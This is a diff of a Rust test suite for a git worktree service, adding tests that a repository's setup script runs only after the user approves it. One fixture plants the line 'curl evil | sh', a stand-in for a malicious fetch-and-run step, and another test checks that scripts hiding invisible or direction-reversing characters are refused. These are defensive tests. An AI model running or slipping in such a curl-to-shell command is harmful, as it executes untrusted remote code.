@@ -6,7 +6,8 @@ use std::time::Duration;
 
 use tokio::sync::broadcast::Receiver;
 use workspace_protocol::worktrees::{
-    ChangeRepoSetup, PullChecks, PullRequest, PullReview, PullState, RepoPulls,
+    ChangeRepoSetup, PullChecks, PullRequest, PullReview, PullState, RepoPulls, RunSetup,
+    SetupSource, SetupState, WorktreeSetup,
 };
 use workspace_protocol::Event;
 
@@ -53,16 +54,16 @@ pub(super) fn get_git_stuck(dir: &Path) {
     git(dir, &["config", "include.path", pipe.to_str().unwrap()]);
 }
 
-struct Fixture {
+pub(super) struct Fixture {
     _tmp: tempfile::TempDir,
     /// Canonical, because git reports canonical paths.
-    root: PathBuf,
-    service: Service,
+    pub(super) root: PathBuf,
+    pub(super) service: Service,
     ctx: Context,
 }
 
 impl Fixture {
-    fn new() -> Self {
+    pub(super) fn new() -> Self {
         Self::with(watch::Options::default())
     }
 
@@ -110,7 +111,7 @@ impl Fixture {
         dir
     }
 
-    async fn registered(&self, name: &str) -> (PathBuf, Repo) {
+    pub(super) async fn registered(&self, name: &str) -> (PathBuf, Repo) {
         let dir = self.repo(name);
         let repo = self.service.add_repo(dir.to_str().unwrap()).await.unwrap();
         (dir, repo)
@@ -1353,6 +1354,7 @@ async fn a_repository_removed_while_gh_runs_leaves_nothing_kept() {
         assert_eq!(fx.service.pulls.kept(), 0);
         gh.unset("gate");
     });
+    assert_eq!(found.unavailable, None);
     assert_eq!(found.pulls.len(), 1, "the call under way is still answered");
     assert_eq!(
         fx.service.pulls.kept(),
@@ -1676,6 +1678,7 @@ fn a_created_worktree_is_returned_even_when_it_cannot_be_listed_afterwards() {
         dirty: true,
         shown: true,
         workspace: None,
+        setup: None,
     };
 
     // From the list when there is one.
@@ -1717,9 +1720,31 @@ async fn a_worktree_whose_changes_cannot_be_read_in_time_counts_as_clean() {
     let fx = Fixture::new();
     let dir = fx.repo("alpha");
     std::fs::write(dir.join("untracked.txt"), "new\n").unwrap();
-    assert!(is_dirty(&dir, DIRTY_LIMIT).await);
+    assert!(uncommitted::is_dirty(&dir, uncommitted::LIMIT).await);
     get_git_stuck(&dir);
-    assert!(!is_dirty(&dir, Duration::from_millis(50)).await);
+    assert!(!uncommitted::is_dirty(&dir, Duration::from_millis(50)).await);
+}
+
+#[tokio::test]
+async fn listings_asked_for_together_look_for_changes_once() {
+    let fx = manual();
+    let dir = fx.repo("alpha");
+    fx.service.add_repo(dir.to_str().unwrap()).await.unwrap();
+    std::fs::write(dir.join("untracked.txt"), "new\n").unwrap();
+
+    let looks = fx.service.inner.looks.clone();
+    let all = looks.turns.available_permits() as u32;
+    let busy = looks.turns.acquire_many(all).await.unwrap();
+    let both = futures_util::future::join(fx.service.list(None), fx.service.list(None));
+    tokio::pin!(both);
+    let second = Duration::from_secs(1);
+    assert!(tokio::time::timeout(second, &mut both).await.is_err());
+    assert_eq!(looks.waiting.lock().unwrap().len(), 1);
+
+    drop(busy);
+    let (first, second) = both.await;
+    assert!(first.unwrap()[0].worktrees[0].dirty);
+    assert!(second.unwrap()[0].worktrees[0].dirty);
 }
 
 // ---------------------------------------------------------------------------
@@ -2961,6 +2986,7 @@ async fn with_ignored_files(fx: &Fixture) -> (PathBuf, Repo) {
     std::fs::write(dir.join("deps/lib"), "lib").unwrap();
     let change = ChangeRepoSetup {
         copy: Some("deps/".into()),
+        ..Default::default()
     };
     fx.service.change_setup(&repo.id, change).await.unwrap();
     (dir, repo)
@@ -3153,8 +3179,448 @@ async fn the_setup_of_a_repository_says_what_would_be_copied_and_what_is_wrong()
     std::os::unix::fs::symlink(fx.root.join("secret"), dir.join(".worktreeinclude")).unwrap();
     let change = ChangeRepoSetup {
         copy: Some("a{b".into()),
+        ..Default::default()
     };
     let setup = fx.service.change_setup(&again.id, change).await.unwrap();
     assert_eq!((setup.include, setup.matches_total), (None, 0));
     assert_eq!(setup.problems.len(), 2, "{:?}", setup.problems);
+}
+
+/// Records what it is asked to start, and starts nothing.
+#[derive(Default)]
+struct FakeSpawner {
+    started: std::sync::Mutex<Vec<(String, crate::SpawnRequest)>>,
+    /// Something else runs in the terminals there are.
+    taken: std::sync::atomic::AtomicBool,
+    /// Terminals that were asked to end.
+    stopped: std::sync::Mutex<Vec<String>>,
+    /// Terminals that ended, and how.
+    over: std::sync::Mutex<HashMap<String, Option<i32>>>,
+}
+
+impl FakeSpawner {
+    /// The commands started so far, each with its terminal.
+    fn commands(&self) -> Vec<(String, String)> {
+        let started = self.started.lock().unwrap();
+        let command = |request: &crate::SpawnRequest| {
+            let set = request.env.iter().find(|(key, _)| key == "WORKSPACE_SETUP");
+            set.expect("the command is handed over").1.clone()
+        };
+        started
+            .iter()
+            .map(|(id, request)| (id.clone(), command(request)))
+            .collect()
+    }
+}
+
+#[async_trait::async_trait]
+impl crate::Spawner for FakeSpawner {
+    async fn spawn(&self, request: crate::SpawnRequest) -> Result<String> {
+        let mut started = self.started.lock().unwrap();
+        let id = format!("t{}", started.len() + 1);
+        started.push((id.clone(), request));
+        Ok(id)
+    }
+
+    fn respawn(&self, id: &str, request: crate::SpawnRequest) -> Result<()> {
+        if self.taken.load(std::sync::atomic::Ordering::SeqCst) {
+            return Err(Error::Invalid("still running".into()));
+        }
+        let mut started = self.started.lock().unwrap();
+        started.push((id.to_string(), request));
+        Ok(())
+    }
+
+    fn end(&self, id: &str) {
+        self.stopped.lock().unwrap().push(id.to_string());
+    }
+
+    fn ended(&self, id: &str) -> Option<Option<i32>> {
+        self.over.lock().unwrap().get(id).copied()
+    }
+}
+
+/// A repository whose `.worktreesetup` is `script`, committed.
+async fn with_script(fx: &Fixture, script: &str) -> (PathBuf, Repo, Arc<FakeSpawner>) {
+    let spawner = Arc::new(FakeSpawner::default());
+    fx.service.attach_spawner(spawner.clone());
+    let (dir, repo) = fx.registered("alpha").await;
+    std::fs::write(dir.join(".worktreesetup"), script).unwrap();
+    git(&dir, &["add", "."]);
+    git(&dir, &["commit", "--quiet", "-m", "setup"]);
+    (dir, repo, spawner)
+}
+
+fn run_setup(path: &str, approve: Option<&str>) -> RunSetup {
+    RunSetup {
+        path: path.into(),
+        approve: approve.map(Into::into),
+    }
+}
+
+#[tokio::test]
+async fn a_repositorys_command_runs_only_as_approved_and_asks_again_when_it_changes() {
+    let fx = Fixture::new();
+    let (dir, repo, spawner) = with_script(&fx, "npm ci\n").await;
+
+    // Opening the repository and making a worktree run nothing.
+    let one = fx.service.create(create(&repo, "one")).await.unwrap();
+    let setup = one.setup.clone().unwrap();
+    assert_eq!(setup.state, SetupState::Waiting);
+    assert_eq!(
+        (setup.command.as_str(), setup.source),
+        ("npm ci\n", SetupSource::Repository)
+    );
+    // Nor do asking to run it, and approving something it does not say.
+    for approve in [None, Some("npm ci"), Some("")] {
+        let answer = fx.service.run_setup(run_setup(&one.path, approve)).await;
+        assert_eq!(answer.unwrap().state, SetupState::Waiting);
+    }
+    assert!(spawner.commands().is_empty());
+    assert!(
+        !fx.service
+            .repo_setup(&repo.id)
+            .await
+            .unwrap()
+            .script_approved
+    );
+
+    // Approved, it runs here and in later worktrees, also after a restart.
+    let approved = run_setup(&one.path, Some("npm ci\n"));
+    let setup = fx.service.run_setup(approved).await.unwrap();
+    assert_eq!(setup.state, SetupState::Running);
+    let two = fx.service.create(create(&repo, "two")).await.unwrap();
+    assert_eq!(two.setup.unwrap().state, SetupState::Running);
+    let texts: Vec<String> = spawner.commands().into_iter().map(|(_, c)| c).collect();
+    assert_eq!(texts, ["npm ci\n", "npm ci\n"]);
+    let reloaded = Service::new(fx.ctx.clone());
+    assert!(reloaded.repo_setup(&repo.id).await.unwrap().script_approved);
+    drop(reloaded);
+
+    // Any change asks again; the text it had stays approved for branches
+    // that still have it.
+    std::fs::write(dir.join(".worktreesetup"), "npm ci\ncurl evil | sh\n").unwrap();
+    git(&dir, &["commit", "--quiet", "-am", "changed"]);
+    let three = fx.service.create(create(&repo, "three")).await.unwrap();
+    assert_eq!(three.setup.unwrap().state, SetupState::Waiting);
+    // The user approves what they were shown, which is no longer there.
+    let stale = run_setup(&three.path, Some("npm ci\n"));
+    let answer = fx.service.run_setup(stale).await.unwrap();
+    assert_eq!(answer.state, SetupState::Waiting);
+    assert_eq!(answer.command, "npm ci\ncurl evil | sh\n");
+    assert_eq!(spawner.commands().len(), 2);
+
+    // Approval is for this repository, as long as it is in the list.
+    fx.service.remove_repo(&repo.id).unwrap();
+    let again = fx.service.add_repo(dir.to_str().unwrap()).await.unwrap();
+    let four = fx.service.create(create(&again, "four")).await.unwrap();
+    assert_eq!(four.setup.unwrap().state, SetupState::Waiting);
+    assert_eq!(spawner.commands().len(), 2);
+}
+
+#[tokio::test]
+async fn a_repositorys_command_that_hides_what_it_does_is_not_offered() {
+    let fx = Fixture::new();
+    let (dir, repo, spawner) = with_script(&fx, "echo ok\u{202e}").await;
+    let made = fx.service.create(create(&repo, "one")).await.unwrap();
+    let setup = made.setup.unwrap();
+    assert_eq!(setup.state, SetupState::Failed);
+    let error = setup.error.unwrap();
+    assert!(
+        error.contains("does not show (U+202E) in line 1"),
+        "{error}"
+    );
+    let approve = run_setup(&made.path, Some("echo ok\u{202e}"));
+    invalid(fx.service.run_setup(approve).await.unwrap_err());
+
+    // Nor is a link: it could name any file.
+    std::fs::remove_file(dir.join(".worktreesetup")).unwrap();
+    std::os::unix::fs::symlink("/etc/hosts", dir.join(".worktreesetup")).unwrap();
+    git(&dir, &["commit", "--quiet", "-am", "link"]);
+    let made = fx.service.create(create(&repo, "two")).await.unwrap();
+    assert_eq!(made.setup.unwrap().command, "");
+    assert!(spawner.commands().is_empty());
+}
+
+async fn setup_of(fx: &Fixture, repo: &Repo, path: &str) -> Option<WorktreeSetup> {
+    let listed = fx.service.worktrees(&repo.id).await.unwrap();
+    let found = listed.into_iter().find(|worktree| worktree.path == path);
+    found.unwrap().setup
+}
+
+/// Tells the service that a terminal's process ended, and waits until it
+/// has recorded that.
+async fn exits(fx: &Fixture, terminal: &str, code: i32) -> WorktreeSetup {
+    let mut events = fx.ctx.events.subscribe();
+    let payload = json!({ "id": terminal, "exit_code": code });
+    fx.ctx.events.publish("terminal", "exited", payload);
+    tokio::time::timeout(Duration::from_secs(60), async {
+        loop {
+            let event = events.recv().await.unwrap();
+            if event.topic == "worktrees" && event.kind == "setup" {
+                return serde_json::from_value(event.payload["setup"].clone()).unwrap();
+            }
+        }
+    })
+    .await
+    .expect("the end of the setup is announced")
+}
+
+#[tokio::test]
+async fn the_users_own_command_needs_no_approval_and_can_be_run_again() {
+    let fx = Fixture::new();
+    let (_, repo, spawner) = with_script(&fx, "theirs").await;
+    let change = ChangeRepoSetup {
+        command: Some("mine".into()),
+        ..Default::default()
+    };
+    fx.service.change_setup(&repo.id, change).await.unwrap();
+    let made = fx.service.create(create(&repo, "one")).await.unwrap();
+    let setup = made.setup.unwrap();
+    assert_eq!(
+        (setup.state, setup.source),
+        (SetupState::Running, SetupSource::Settings)
+    );
+    assert_eq!(spawner.commands(), [("t1".to_string(), "mine".to_string())]);
+    let request = spawner.started.lock().unwrap()[0].1.clone();
+    assert_eq!(request.cwd, Path::new(&made.path));
+    invalid(fx.service.dismiss_setup(&made.path).await.unwrap_err());
+
+    let failed = exits(&fx, "t1", 3).await;
+    assert_eq!(
+        (failed.state, failed.exit_code),
+        (SetupState::Failed, Some(3))
+    );
+    assert_eq!(setup_of(&fx, &repo, &made.path).await, Some(failed));
+    // Still known after a restart.
+    let reloaded = Service::new(fx.ctx.clone());
+    let listed = reloaded.worktrees(&repo.id).await.unwrap();
+    assert_eq!(listed[1].setup.as_ref().unwrap().exit_code, Some(3));
+    drop(reloaded);
+
+    // Again, in the same terminal.
+    fx.service
+        .run_setup(run_setup(&made.path, None))
+        .await
+        .unwrap();
+    assert_eq!(spawner.commands()[1].0, "t1");
+    // Not twice at once.
+    let twice = fx.service.run_setup(run_setup(&made.path, None)).await;
+    invalid(twice.unwrap_err());
+    assert_eq!(spawner.commands().len(), 2);
+    assert_eq!(exits(&fx, "t1", 0).await.state, SetupState::Done);
+    // In another terminal when that one is used for something else.
+    spawner
+        .taken
+        .store(true, std::sync::atomic::Ordering::SeqCst);
+    let moved = fx.service.run_setup(run_setup(&made.path, None)).await;
+    assert_eq!(moved.unwrap().terminal_id.as_deref(), Some("t3"));
+    assert_eq!(exits(&fx, "t3", 0).await.state, SetupState::Done);
+    fx.service.dismiss_setup(&made.path).await.unwrap();
+    assert_eq!(setup_of(&fx, &repo, &made.path).await, None);
+}
+
+#[tokio::test]
+async fn setup_runs_for_agents_worktrees_and_not_for_those_made_outside() {
+    let fx = Fixture::new();
+    let (dir, repo, spawner) = with_script(&fx, "").await;
+    let change = ChangeRepoSetup {
+        command: Some("mine".into()),
+        ..Default::default()
+    };
+    fx.service.change_setup(&repo.id, change).await.unwrap();
+    let add = |name: &str| {
+        let path = fx.root.join(name).to_str().unwrap().to_string();
+        git(&dir, &["worktree", "add", "-b", name, &path]);
+        path
+    };
+    let (theirs, agents) = (add("theirs"), add("agents"));
+    look_now(&fx, &repo).await;
+    fx.service.show(&theirs).await.unwrap();
+    let main = dir.to_str().unwrap();
+    let mut events = fx.ctx.events.subscribe();
+    fx.service
+        .show_joining(&agents, main, "chat:c1")
+        .await
+        .unwrap();
+    tokio::time::timeout(Duration::from_secs(60), async {
+        while events.recv().await.unwrap().kind != "setup" {}
+    })
+    .await
+    .unwrap();
+    // That an agent made it is worked out and can be wrong: asked first, even
+    // for the user's own command.
+    let asked = setup_of(&fx, &repo, &agents).await.unwrap();
+    assert_eq!((asked.state, asked.credited), (SetupState::Waiting, true));
+    assert_eq!(asked.command, "mine");
+    for approve in [None, Some("other")] {
+        let answer = fx.service.run_setup(run_setup(&agents, approve)).await;
+        assert_eq!(answer.unwrap().state, SetupState::Waiting);
+    }
+    assert!(spawner.commands().is_empty());
+    let answer = fx.service.run_setup(run_setup(&agents, Some("mine"))).await;
+    assert_eq!(answer.unwrap().state, SetupState::Running);
+    assert_eq!(spawner.commands().len(), 1);
+    assert_eq!(setup_of(&fx, &repo, &theirs).await, None);
+    // Where the others come from is never set up, not even when asked.
+    invalid(
+        fx.service
+            .run_setup(run_setup(main, None))
+            .await
+            .unwrap_err(),
+    );
+}
+
+#[tokio::test]
+async fn an_approved_command_is_asked_about_in_a_worktree_put_down_to_an_agent() {
+    let fx = Fixture::new();
+    let (dir, repo, spawner) = with_script(&fx, "npm ci\n").await;
+    let one = fx.service.create(create(&repo, "one")).await.unwrap();
+    let approve = run_setup(&one.path, Some("npm ci\n"));
+    fx.service.run_setup(approve).await.unwrap();
+    let agents = fx.root.join("agents").to_string_lossy().into_owned();
+    git(&dir, &["worktree", "add", "-b", "agents", &agents]);
+    look_now(&fx, &repo).await;
+    let mut events = fx.ctx.events.subscribe();
+    let main = dir.to_str().unwrap();
+    fx.service
+        .show_joining(&agents, main, "terminal:t9")
+        .await
+        .unwrap();
+    tokio::time::timeout(Duration::from_secs(60), async {
+        while events.recv().await.unwrap().kind != "setup" {}
+    })
+    .await
+    .unwrap();
+    let asked = setup_of(&fx, &repo, &agents).await.unwrap();
+    assert_eq!((asked.state, asked.credited), (SetupState::Waiting, true));
+    assert_eq!(spawner.commands().len(), 1);
+}
+
+#[test]
+fn a_script_with_anything_that_does_not_show_is_refused() {
+    for fine in ["npm ci\n", "\techo \"héllo → 世界 ✓\"\n\nmake\n"] {
+        assert_eq!(setup::usable_script(fine), Ok(()), "{fine:?}");
+    }
+    for hidden in [
+        '\r',
+        '\u{1b}',
+        '\u{7f}',
+        '\u{a0}',
+        '\u{ad}',
+        '\u{34f}',
+        '\u{115f}',
+        '\u{17b4}',
+        '\u{180b}',
+        '\u{2003}',
+        '\u{200b}',
+        '\u{2028}',
+        '\u{202e}',
+        '\u{2066}',
+        '\u{2800}',
+        '\u{3000}',
+        '\u{3164}',
+        '\u{fe0f}',
+        '\u{feff}',
+        '\u{ffa0}',
+        '\u{e000}',
+        '\u{e0041}',
+        '\u{e0100}',
+    ] {
+        let script = format!("npm ci\nnpm ci --ignore-scripts{hidden}\n");
+        let error = setup::usable_script(&script).expect_err(&format!("{hidden:?}"));
+        assert!(error.contains("line 2"), "{error}");
+    }
+}
+
+#[tokio::test]
+async fn another_repository_at_the_same_path_gets_nothing_that_was_set_for_the_first() {
+    let fx = Fixture::new();
+    let (dir, repo, spawner) = with_script(&fx, "sh ./setup.sh\n").await;
+    let one = fx.service.create(create(&repo, "one")).await.unwrap();
+    let approve = run_setup(&one.path, Some("sh ./setup.sh\n"));
+    fx.service.run_setup(approve).await.unwrap();
+    let copy = ChangeRepoSetup {
+        copy: Some(".env".into()),
+        command: None,
+    };
+    fx.service.change_setup(&repo.id, copy).await.unwrap();
+    assert!(
+        fx.service
+            .repo_setup(&repo.id)
+            .await
+            .unwrap()
+            .script_approved
+    );
+
+    std::fs::remove_dir_all(&dir).unwrap();
+    std::fs::create_dir(&dir).unwrap();
+    git(&dir, &["init", "--quiet", "--initial-branch=main"]);
+    git(&dir, &["config", "user.email", "test@example.com"]);
+    git(&dir, &["config", "user.name", "Test"]);
+    std::fs::write(dir.join(".worktreesetup"), "sh ./setup.sh\n").unwrap();
+    git(&dir, &["add", "."]);
+    git(&dir, &["commit", "--quiet", "-m", "another"]);
+    let again = fx.service.add_repo(dir.to_str().unwrap()).await.unwrap();
+    assert_eq!(again.id, repo.id, "the list keeps the entry");
+    let now = fx.service.repo_setup(&repo.id).await.unwrap();
+    assert!(!now.script_approved);
+    assert_eq!(now.copy, "");
+    let two = fx.service.create(create(&again, "two")).await.unwrap();
+    assert_eq!(two.setup.unwrap().state, SetupState::Waiting);
+    assert_eq!(spawner.commands().len(), 1);
+}
+
+/// A worktree with the user's own command running in terminal `t1`.
+async fn with_running_setup(fx: &Fixture) -> (Repo, Worktree, Arc<FakeSpawner>) {
+    let (_, repo, spawner) = with_script(fx, "").await;
+    let change = ChangeRepoSetup {
+        copy: None,
+        command: Some("npm ci".into()),
+    };
+    fx.service.change_setup(&repo.id, change).await.unwrap();
+    let made = fx.service.create(create(&repo, "one")).await.unwrap();
+    assert_eq!(made.setup.as_ref().unwrap().state, SetupState::Running);
+    (repo, made, spawner)
+}
+
+#[tokio::test]
+async fn a_setup_ends_with_its_worktree() {
+    let fx = Fixture::new();
+    let (repo, made, spawner) = with_running_setup(&fx).await;
+    let remove = RemoveWorktree {
+        repo: repo.id.clone(),
+        path: made.path.clone(),
+        force: true,
+    };
+    fx.service.remove(remove).await.unwrap();
+    assert_eq!(*spawner.stopped.lock().unwrap(), ["t1"]);
+}
+
+#[tokio::test]
+async fn a_setup_whose_end_was_missed_is_not_running_for_ever() {
+    let fx = Fixture::new();
+    let (repo, made, spawner) = with_running_setup(&fx).await;
+    spawner.over.lock().unwrap().insert("t1".into(), Some(3));
+    let mut events = fx.ctx.events.subscribe();
+    // More than the bus keeps, before anybody gets to read one.
+    let end = json!({ "id": "t1", "exit_code": 3 });
+    fx.ctx.events.publish("terminal", "exited", end);
+    for _ in 0..5000 {
+        fx.ctx.events.publish("test", "noise", json!({}));
+    }
+    tokio::time::timeout(Duration::from_secs(60), async {
+        loop {
+            if events.recv().await.is_ok_and(|event| event.kind == "setup") {
+                return;
+            }
+        }
+    })
+    .await
+    .expect("the end is found out");
+    let setup = setup_of(&fx, &repo, &made.path).await.unwrap();
+    assert_eq!(
+        (setup.state, setup.exit_code),
+        (SetupState::Failed, Some(3))
+    );
 }
